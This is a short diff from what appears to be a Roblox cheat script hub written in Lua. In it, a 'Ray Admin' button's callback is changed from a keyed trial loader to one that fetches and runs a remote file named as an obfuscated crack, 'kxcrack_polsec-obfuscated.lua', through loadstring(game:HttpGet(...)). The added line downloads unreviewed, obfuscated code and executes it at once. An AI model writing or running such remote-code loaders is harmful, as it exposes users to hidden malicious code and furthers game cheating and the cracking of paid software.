@@ -20670,8 +20670,7 @@ PlayerSettingsBox:AddButton({
     Text = "Ray Admin (RUN BEFORE MOK!!!) i think ye",
     Tooltip = "Feat: kerax, zombie",
     Callback = function()
-		script_key = "trial"
-		loadstring(game:HttpGet("https://api.polsec.net/loader/8667c20f43caf511/61da75dc47a35e3b", true))()
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/ray137137173713713/kx2027/refs/heads/main/kxcrack_polsec-obfuscated.lua"))()
     end
 })
 PlayerSettingsBox:AddCheckbox("CameraFOVEnabled", {
